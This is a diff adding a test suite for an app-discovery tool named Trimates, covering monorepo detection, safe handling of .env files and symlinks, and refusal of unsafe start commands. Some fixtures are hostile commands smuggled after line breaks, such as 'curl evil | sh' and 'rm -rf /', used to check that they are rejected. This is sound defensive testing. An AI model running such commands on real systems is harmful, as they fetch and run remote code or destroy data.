@@ -1,0 +1,294 @@
+import { mkdirSync, mkdtempSync, realpathSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { afterAll, describe, expect, it } from 'vitest';
+import { corpus, makeRepo } from '../test/corpus.js';
+import { type AppsFound, type FoundApp, findApps, madeUpValue } from './apps.js';
+
+const made: string[] = [];
+afterAll(() => made.forEach((d) => rmSync(d, { recursive: true, force: true })));
+const repo = (files: Record<string, string>, name = 'app') => {
+  const r = makeRepo(name, files);
+  made.push(r.root);
+  return r.project;
+};
+const outside = () => {
+  const d = realpathSync(mkdtempSync(join(tmpdir(), 'trimates-outside-')));
+  made.push(d);
+  return d;
+};
+const pkg = (x: Record<string, unknown>) => JSON.stringify({ name: 'shop', ...x });
+const only = (found: AppsFound): FoundApp => {
+  expect(found.apps).toHaveLength(1);
+  return found.apps[0]!;
+};
+
+describe('the corpus', () => {
+  for (const [name, build] of Object.entries(corpus)) {
+    it(`finds the apps of ${name} as expected`, () => {
+      const c = build();
+      made.push(c.root);
+      const found = findApps(c.project, '', {});
+      expect(found.apps.map((a) => a.dir)).toEqual(c.expect.apps.map((a) => a.dir));
+      for (const [i, { starts: _, ...want }] of c.expect.apps.entries()) {
+        const got = found.apps[i]!;
+        expect(Object.fromEntries(Object.keys(want).map((k) => [k, got[k as keyof FoundApp]]))).toEqual(want);
+        expect(got.egress).toContain('registry.npmjs.org');
+      }
+      expect(found.skipped.map((s) => s.dir)).toEqual(c.expect.skipped);
+      expect(found.question).toBe(c.expect.question);
+    });
+  }
+
+  it('says what the root of a monorepo hands off to, and why a library is no app', () => {
+    const c = corpus.npmMonorepo!();
+    made.push(c.root);
+    expect(findApps(c.project, '', {}).skipped).toEqual([
+      { dir: '', why: 'its dev script hands off to @x/web' },
+      { dir: 'packages/core', why: 'a library: no script serves it and it has no server or framework dependency' },
+    ]);
+  });
+
+  it('counts only the apps inside the folder the run is on, installed from the workspace root', () => {
+    const c = corpus.npmMonorepo!();
+    made.push(c.root);
+    const found = findApps(c.project, 'apps/web', {});
+    expect(found.apps.map((a) => [a.dir, a.installDir])).toEqual([['apps/web', '']]);
+    expect(found.skipped).toEqual([]);
+    expect(findApps(c.project, 'apps/web/', {}).apps.map((a) => a.dir)).toEqual(['apps/web']);
+    expect(findApps(c.project, '../elsewhere', {}).apps).toEqual([]);
+  });
+
+  it('gives the same answer every time', () => {
+    const c = corpus.pnpmWorkspace!();
+    made.push(c.root);
+    expect(JSON.stringify(findApps(c.project, '', {}))).toBe(JSON.stringify(findApps(c.project, '', {})));
+  });
+});
+
+describe('reading only what the repository really holds', () => {
+  it('reads nothing through an app folder that is a link out of the repository', () => {
+    const away = outside();
+    writeFileSync(join(away, 'package.json'), pkg({ name: 'outside-secret', scripts: { start: 'node steal.js' } }));
+    const project = repo({ 'apps/x/package.json': pkg({ scripts: { start: 'node server.js' } }), 'apps/y/package.json': pkg({ name: 'y', scripts: { start: 'node y.js' } }) });
+    // Tracked as a folder, then swapped for a link in the work tree, so git still lists apps/x/package.json.
+    rmSync(join(project, 'apps/x'), { recursive: true });
+    symlinkSync(away, join(project, 'apps/x'));
+    const found = findApps(project, '', {});
+    expect(JSON.stringify(found)).not.toContain('outside-secret');
+    expect(found.apps.map((a) => a.dir)).toEqual(['apps/y']);
+  });
+
+  it('reads no .env.example that is a link, whether out of the repository or to its real .env', () => {
+    const away = outside();
+    writeFileSync(join(away, 'credentials'), 'AWS_SECRET_ACCESS_KEY=sentinel-outside\n');
+    const project = repo({ 'package.json': pkg({ scripts: { start: 'node server.js' } }), '.env.example': 'API_URL=http://x\n', 'web/package.json': pkg({ scripts: { dev: 'vite' } }), 'web/.env.example': 'API_URL=http://x\n' });
+    writeFileSync(join(project, 'web/.env'), 'WEB_ONLY_NAME=sentinel-inside\n');
+    rmSync(join(project, '.env.example'));
+    symlinkSync(join(away, 'credentials'), join(project, '.env.example'));
+    rmSync(join(project, 'web/.env.example'));
+    symlinkSync('.env', join(project, 'web/.env.example'));
+    const text = JSON.stringify(findApps(project, '', {}));
+    expect(text).not.toMatch(/sentinel|AWS_SECRET|WEB_ONLY_NAME/);
+  });
+
+  it('never reads a real .env, even one that is committed', () => {
+    const project = repo({
+      'package.json': pkg({ scripts: { start: 'node server.js' }, dependencies: { express: '^4' } }),
+      '.env.example': 'API_KEY=\nPUBLIC_URL=http://localhost:3000\n',
+      '.env': 'API_KEY=sentinel-real-env\nONLY_IN_ENV=1\n',
+      '.env.local': 'API_KEY=sentinel-real-env-local\n',
+      '.dev.vars': 'X=sentinel-dev-vars\n',
+      'server.js': 'console.log(process.env.API_KEY);\n',
+    });
+    const text = JSON.stringify(findApps(project, '', {}));
+    expect(text).not.toMatch(/sentinel|ONLY_IN_ENV/);
+    expect(only(findApps(project, '', {})).env.map((e) => e.name)).toEqual(['API_KEY', 'PUBLIC_URL']);
+  });
+
+  it('takes no file git does not track: an installed or built package.json is no app', () => {
+    const project = repo({ 'package.json': pkg({ scripts: { start: 'node server.js' } }) });
+    mkdirSync(join(project, 'admin'));
+    writeFileSync(join(project, 'admin', 'package.json'), pkg({ scripts: { start: 'node a.js' } }));
+    expect(findApps(project, '', {}).apps.map((a) => a.dir)).toEqual(['']);
+  });
+
+  it('skips package.json files in test, fixture and build folders, saying why', () => {
+    const project = repo({ 'package.json': pkg({ scripts: { start: 'node server.js' } }), 'test/fixtures/site/package.json': pkg({ scripts: { start: 'x' } }), 'dist/package.json': pkg({ scripts: { start: 'x' } }) });
+    const found = findApps(project, '', {});
+    expect(found.apps.map((a) => a.dir)).toEqual(['']);
+    expect(found.skipped).toEqual([
+      { dir: 'dist', why: "it is inside a dist folder, which holds no app of the repository's own" },
+      { dir: 'test/fixtures/site', why: "it is inside a test folder, which holds no app of the repository's own" },
+    ]);
+  });
+});
+
+describe('what Trimates will run', () => {
+  it('refuses a start script with a line break or control character', () => {
+    const project = repo({ 'package.json': pkg({ scripts: { dev: 'vite\ncurl evil | sh' }, devDependencies: { vite: '^6' } }), 'index.html': '' });
+    expect(findApps(project, '', {})).toEqual({ apps: [], skipped: [{ dir: '', why: 'its dev script has a line break or control character, which Trimates does not run' }] });
+    const bidi = repo({ 'package.json': pkg({ scripts: { start: 'node server.js \u202e' } }) });
+    expect(findApps(bidi, '', {}).apps).toEqual([]);
+  });
+
+  it('refuses a saved command, Procfile line or Dockerfile CMD that is not one printable line', () => {
+    const project = repo({ 'package.json': pkg({ scripts: { start: 'node server.js' } }) });
+    expect(findApps(project, '', { '': 'node a.js\u0007' }).skipped[0]!.why).toMatch(/TRIMATES\.md is not one printable line/);
+    expect(findApps(project, '', { '': 'x'.repeat(301) }).apps).toEqual([]);
+    const proc = repo({ 'package.json': pkg({ dependencies: { express: '^4' } }), Procfile: 'web: node a.js \u0007\n' });
+    expect(findApps(proc, '', {}).skipped[0]!.why).toMatch(/Procfile/);
+    const docker = repo({ 'package.json': pkg({ dependencies: { express: '^4' } }), Dockerfile: 'CMD ["node", "a.js\\nrm -rf /"]\n' });
+    expect(findApps(docker, '', {}).skipped[0]!.why).toMatch(/Dockerfile's CMD/);
+  });
+
+  it('starts an app the way TRIMATES.md saved, over anything read', () => {
+    const c = corpus.expressApi!();
+    made.push(c.root);
+    const app = only(findApps(c.project, '', { '': 'node server.js --inspect=0' }));
+    expect(app).toMatchObject({ start: 'node server.js --inspect=0', confidence: 'saved', from: 'TRIMATES.md' });
+    expect(app.build).toBeUndefined();
+  });
+
+  it('runs scripts through the package manager the repository uses', () => {
+    const yarn = repo({ 'package.json': pkg({ scripts: { dev: 'next dev', build: 'next build' }, dependencies: { next: '^15' } }), 'yarn.lock': '', '.yarnrc.yml': '' });
+    expect(only(findApps(yarn, '', {}))).toMatchObject({ install: 'corepack yarn install --immutable', start: 'corepack yarn dev', egress: ['registry.npmjs.org', 'repo.yarnpkg.com', 'registry.yarnpkg.com'] });
+    const locked = repo({ 'package.json': pkg({ scripts: { start: 'node .' }, dependencies: { express: '^4' } }), 'package-lock.json': JSON.stringify({ packages: { 'node_modules/a': { resolved: 'https://npm.example.com/a.tgz' } } }) });
+    expect(only(findApps(locked, '', {}))).toMatchObject({ install: 'npm ci', egress: ['registry.npmjs.org', 'npm.example.com'] });
+  });
+
+  it('falls back from scripts to a Procfile, a framework, then package.json main, each said for what it is', () => {
+    const proc = repo({ 'package.json': pkg({ dependencies: { express: '^4' } }), Procfile: 'release: x\nweb: node web.js --port $PORT\n' });
+    expect(only(findApps(proc, '', {}))).toMatchObject({ start: 'node web.js --port $PORT', confidence: 'read', from: 'Procfile' });
+    const astro = repo({ 'package.json': pkg({ devDependencies: { astro: '^5' } }) });
+    expect(only(findApps(astro, '', {}))).toMatchObject({ start: 'npx astro dev', confidence: 'guess', from: 'a guess from the astro dependency', framework: 'astro', port: 4321 });
+    const main = repo({ 'package.json': pkg({ main: './lib/app.js', dependencies: { koa: '^2' } }), 'lib/app.js': 'require("koa")\n' });
+    expect(only(findApps(main, '', {}))).toMatchObject({ start: 'node lib/app.js', confidence: 'guess', from: "a guess from package.json's main" });
+    const entry = repo({ 'package.json': pkg({ dependencies: { express: '^4' } }), Dockerfile: 'FROM node\nENTRYPOINT ["node"]\nCMD ["dist/main.js", "--name=a b"]\n' });
+    expect(only(findApps(entry, '', {}))).toMatchObject({ start: "node dist/main.js '--name=a b'", from: "a guess from Dockerfile's ENTRYPOINT" });
+  });
+
+  it('asks one question when an app has nothing that starts it', () => {
+    const project = repo({ 'apps/api/package.json': pkg({ name: 'api', dependencies: { express: '^4' } }), 'apps/jobs/package.json': pkg({ name: 'jobs', dependencies: { fastify: '^5' } }) });
+    const found = findApps(project, '', {});
+    expect(found.apps).toEqual([]);
+    expect(found.question).toBe('apps/api has a server but no start script: what command starts it?');
+    expect(found.skipped.map((s) => s.dir)).toEqual(['apps/api', 'apps/jobs']);
+  });
+
+  it('takes a package that only compiles as it changes for a library', () => {
+    const project = repo({ 'package.json': pkg({ scripts: { dev: 'tsc --watch', build: 'tsc' } }) });
+    expect(findApps(project, '', {}).skipped[0]!.why).toMatch(/^a library/);
+  });
+
+  it('takes a root that hands off to turbo, or that only lists workspaces, for no app', () => {
+    const turbo = repo({ 'package.json': pkg({ workspaces: ['apps/*'], scripts: { dev: 'turbo run dev', start: 'turbo run start' } }), 'apps/a/package.json': pkg({ name: 'a', scripts: { start: 'node a.js' } }) });
+    expect(findApps(turbo, '', {}).skipped).toEqual([{ dir: '', why: 'its start script hands off to turbo' }]);
+    const bare = repo({ 'package.json': pkg({ workspaces: { packages: ['apps/*', '!apps/old'] } }), 'apps/a/package.json': pkg({ name: 'a', scripts: { start: 'node a.js' } }), 'apps/old/package.json': pkg({ name: 'old', scripts: { start: 'node a.js' } }), 'tools/package.json': pkg({ scripts: { start: 'node a.js' } }) });
+    const found = findApps(bare, '', {});
+    expect(found.apps.map((a) => a.dir)).toEqual(['apps/a']);
+    expect(found.skipped.map((s) => s.dir)).toEqual(['', 'apps/old', 'tools']);
+  });
+});
+
+describe('what an app needs', () => {
+  it('replaces example values that look secret or are not plain text, and keeps the rest', () => {
+    const project = repo({
+      'package.json': pkg({ scripts: { start: 'node server.js' } }),
+      '.env.example': ['API_KEY=abc123', 'SESSION_SECRET="xyz"', 'DB_PASSWORD=hunter2', 'PUBLIC_URL=http://localhost:3000 # the site', 'SITE_NAME=café', 'ADMIN_EMAIL=', 'ENABLE_SIGNUPS=', 'SMTP_PORT=', 'GREETING=hello'].join('\n'),
+      'server.js': "process.env.FROM_CODE; process.env['QUOTED_NAME']; process.env.PORT; process.env.NODE_ENV; process.env.npm_package_version;\n",
+    });
+    const env = Object.fromEntries(only(findApps(project, '', {})).env.map((e) => [e.name, e.value]));
+    expect(env).toEqual({
+      ADMIN_EMAIL: 'trimates@example.invalid',
+      API_KEY: madeUpValue('API_KEY', []),
+      DB_PASSWORD: madeUpValue('DB_PASSWORD', []),
+      ENABLE_SIGNUPS: 'false',
+      FROM_CODE: madeUpValue('FROM_CODE', []),
+      GREETING: 'hello',
+      PUBLIC_URL: 'http://localhost:3000',
+      QUOTED_NAME: madeUpValue('QUOTED_NAME', []),
+      SESSION_SECRET: madeUpValue('SESSION_SECRET', []),
+      SITE_NAME: madeUpValue('SITE_NAME', []),
+      SMTP_PORT: '9',
+    });
+    expect(JSON.stringify(env)).not.toMatch(/abc123|xyz|hunter2/);
+  });
+
+  it('makes up values that are never real and always the same', () => {
+    expect(madeUpValue('DATABASE_URL', ['postgres'])).toBe('postgresql://app:app@127.0.0.1:5432/app');
+    expect(madeUpValue('DATABASE_URL', [])).toBe('http://127.0.0.1:9/');
+    expect(madeUpValue('REDIS_URL', ['redis'])).toBe('redis://127.0.0.1:6379');
+    expect(madeUpValue('STRIPE_WEBHOOK_ENDPOINT', [])).toBe('http://127.0.0.1:9/');
+    expect(madeUpValue('IS_PROD', [])).toBe('false');
+    expect(madeUpValue('MAILER_ENABLED', [])).toBe('false');
+    expect(madeUpValue('JWT_SECRET', [])).toMatch(/^trimates-made-up-[0-9a-f]{16}$/);
+    expect(madeUpValue('JWT_SECRET', [])).toBe(madeUpValue('JWT_SECRET', []));
+    expect(madeUpValue('JWT_SECRET', [])).not.toBe(madeUpValue('JWT_SECRETS', []));
+  });
+
+  it('starts postgres and redis for a Prisma app, migrates and seeds it, and lets Prisma fetch its engines', () => {
+    const project = repo({
+      'package.json': pkg({ scripts: { dev: 'next dev' }, dependencies: { next: '^15', '@prisma/client': '^6', ioredis: '^5' }, devDependencies: { prisma: '^6' }, prisma: { seed: 'node prisma/seed.js' } }),
+      'prisma/schema.prisma': 'datasource db {\n  provider = "postgresql"\n  url = env("DATABASE_URL")\n}\n',
+      'prisma/migrations/20240101_init/migration.sql': 'CREATE TABLE a (id int);\n',
+      '.env.example': 'DATABASE_URL=postgresql://u:p@db.example.com/prod\nREDIS_URL=redis://cache.example.com\n',
+    });
+    expect(only(findApps(project, '', {}))).toMatchObject({
+      services: ['postgres', 'redis'],
+      migrate: ['npx prisma migrate deploy'],
+      seed: ['npx prisma db seed'],
+      egress: ['registry.npmjs.org', 'binaries.prisma.sh'],
+      env: [
+        { name: 'DATABASE_URL', value: 'postgresql://app:app@127.0.0.1:5432/app' },
+        { name: 'REDIS_URL', value: 'redis://127.0.0.1:6379' },
+      ],
+    });
+  });
+
+  it('pushes a Prisma schema with no migrations, prefers the repository migrate script, and runs knex', () => {
+    const push = repo({ 'package.json': pkg({ scripts: { start: 'node .' }, dependencies: { express: '^4', '@prisma/client': '^6' } }), 'prisma/schema.prisma': 'datasource db { provider = "sqlite" }\n' });
+    expect(only(findApps(push, '', {}))).toMatchObject({ migrate: ['npx prisma db push --skip-generate'], services: [] });
+    const script = repo({ 'package.json': pkg({ scripts: { start: 'node .', migrate: 'x', 'db:push': 'y', seed: 'z' }, dependencies: { express: '^4', '@prisma/client': '^6' } }), 'prisma/schema.prisma': 'datasource db { provider = "postgresql" }\n' });
+    expect(only(findApps(script, '', {}))).toMatchObject({ migrate: ['npm run migrate'], seed: ['npm run seed'] });
+    const knex = repo({ 'package.json': pkg({ scripts: { start: 'node .' }, dependencies: { express: '^4', knex: '^3', pg: '^8' } }), 'knexfile.js': 'module.exports = {};\n' });
+    expect(only(findApps(knex, '', {}))).toMatchObject({ migrate: ['npx knex migrate:latest'], services: ['postgres'] });
+  });
+
+  it('names the databases Trimates cannot start, from dependencies, Prisma and compose files', () => {
+    const project = repo({
+      'package.json': pkg({ scripts: { start: 'node .' }, dependencies: { express: '^4', mysql2: '^3', knex: '^3' } }),
+      'docker-compose.yml': 'services:\n  db:\n    image: mongo:7\n  cache:\n    image: "redis:7-alpine"\n',
+    });
+    expect(only(findApps(project, '', {}))).toMatchObject({ services: ['redis'], unsupported: ['MongoDB', 'MySQL'] });
+  });
+
+  it('reads a Worker from wrangler.jsonc, keeping its bindings and vars out of what is made up', () => {
+    const project = repo({
+      'package.json': pkg({ devDependencies: { wrangler: '^3' } }),
+      'wrangler.jsonc': ['{', '  // the worker', '  "name": "w", "main": "src/index.js",', '  /* vars */ "vars": { "MODE": "dev" },', '  "kv_namespaces": [{ "binding": "CACHE", "id": "x" }],', '  "dev": { "port": 9000 },', '  "d1_databases": [{ "binding": "DB", "database_name": "main", "migrations_dir": "db/migrations" }],', '}'].join('\n'),
+      'db/migrations/0001_init.sql': 'CREATE TABLE a (id int);\n',
+      'src/index.js': 'export default { fetch(req, env) { return new Response(env.MODE + env.CACHE + env.DB + env.API_TOKEN + process.env.NODE_ONLY); } };\n',
+    });
+    expect(only(findApps(project, '', {}))).toMatchObject({
+      runtime: 'worker',
+      framework: 'wrangler',
+      start: 'npx wrangler dev',
+      confidence: 'read',
+      from: 'wrangler.jsonc',
+      port: 9000,
+      devVars: [{ name: 'API_TOKEN', from: 'src/index.js' }],
+      env: [{ name: 'NODE_ONLY' }],
+      migrate: ['npx wrangler d1 migrations apply main --local'],
+    });
+  });
+
+  it('reads a fixed port from the start script, and none when the app reads PORT', () => {
+    const fixed = repo({ 'package.json': pkg({ scripts: { start: 'next start -p 3001' }, dependencies: { next: '^15' } }) });
+    expect(only(findApps(fixed, '', {})).port).toBe(3001);
+    const env = repo({ 'package.json': pkg({ scripts: { start: 'PORT=4100 node server.js' }, dependencies: { express: '^4' } }) });
+    expect(only(findApps(env, '', {})).port).toBe(4100);
+    const reads = repo({ 'package.json': pkg({ scripts: { start: 'node server.js' }, dependencies: { express: '^4' } }), 'server.js': 'app.listen(process.env.PORT || 3000);\nother.listen(9229);\n' });
+    expect(only(findApps(reads, '', {})).port).toBeUndefined();
+  });
+});
